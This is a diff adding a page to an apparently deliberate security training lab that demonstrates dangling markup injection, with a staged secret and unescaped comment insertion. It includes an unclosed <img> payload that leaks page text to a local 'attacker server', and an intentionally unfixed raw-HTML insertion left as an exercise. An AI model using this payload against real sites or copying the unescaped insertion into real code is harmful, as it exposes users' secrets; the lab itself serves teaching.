@@ -1,0 +1,76 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Dangling Markup &mdash; Legacy Admin Tool</title>
+  <link rel="stylesheet" href="css/style.css">
+</head>
+<body>
+  <div class="topbar"><a href="index.html">&larr; Legacy Admin Tools</a></div>
+  <div class="wrap">
+    <h1>Dangling Markup Injection (#16) &mdash; limited, staged demo</h1>
+    <div id="flagbar"></div>
+    <div class="box">
+      <p class="muted">
+        <b>Staged on purpose:</b> real-world reliability for this attack varies by browser
+        and by what markup happens to sit after the injection point. Here, WE deliberately
+        place a "secret" as plain text right after the comment, with no quote in between,
+        so the demo is reliable. That's the honest caveat from the slide deck.
+      </p>
+      <p class="muted">Paste this EXACT payload into the comment box (note: no closing quote, on purpose):</p>
+      <pre style="background:#eee; padding:8px; overflow-x:auto;">&lt;img src="http://localhost:4000/capture?attack=dangling_markup&amp;leak=</pre>
+      <textarea id="input" rows="2"></textarea>
+      <button id="render">Post comment</button>
+    </div>
+    <div class="box">
+      <h3>Page layout (fixed, not attacker-controlled)</h3>
+      <div id="comment-area"></div>
+      <p>Your one-time account recovery code is: <b>ABC-123-SECRET</b></p>
+      <div data-terminator="end"></div>
+      <p class="muted">
+        If the injected &lt;img&gt; tag's quote is never closed, the browser's parser keeps
+        reading raw text -- including the recovery code above -- as part of the image's
+        <code>src</code>, until it hits the NEXT quote character anywhere later in the page
+        (the one on this line). That whole span gets requested as a URL, straight to the
+        attacker server.
+      </p>
+    </div>
+    <p class="muted">Check the <a href="http://localhost:4000" target="_blank">attacker server dashboard</a> for a captured <code>leak</code> value containing the recovery code.</p>
+  </div>
+
+  <script src="js/jquery-3.6.0.min.js"></script>
+  <script src="js/config.js"></script>
+  <script>
+    function escapeHtml(s) {
+      return String(s)
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#39;');
+    }
+
+    loadFlags(function (isVulnerable) {
+      $('#flagbar').html('<div class="flagbar">dangling_markup: ' + (isVulnerable('dangling_markup') ? 'VULNERABLE' : 'fixed') + '</div>');
+
+      $('#render').on('click', function () {
+        var raw = $('#input').val();
+        var vulnerable = isVulnerable('dangling_markup');
+
+        if (vulnerable) {
+          // VULNERABLE: the comment is inserted as raw HTML. An unclosed
+          // attribute quote keeps "eating" markup -- and plain text -- until
+          // the next quote anywhere later on the page.
+          $('#comment-area').html(raw);
+        } else {
+          // TODO(you): fix for Dangling Markup Injection (#16). Encode the
+          // comment's quotes (and <, >, &) before insertion -- or just use
+          // .text() -- so an unclosed attribute can never escape the
+          // comment box. For now this still inserts raw HTML.
+          $('#comment-area').html(raw);
+        }
+      });
+    });
+  </script>
+</body>
+</html>
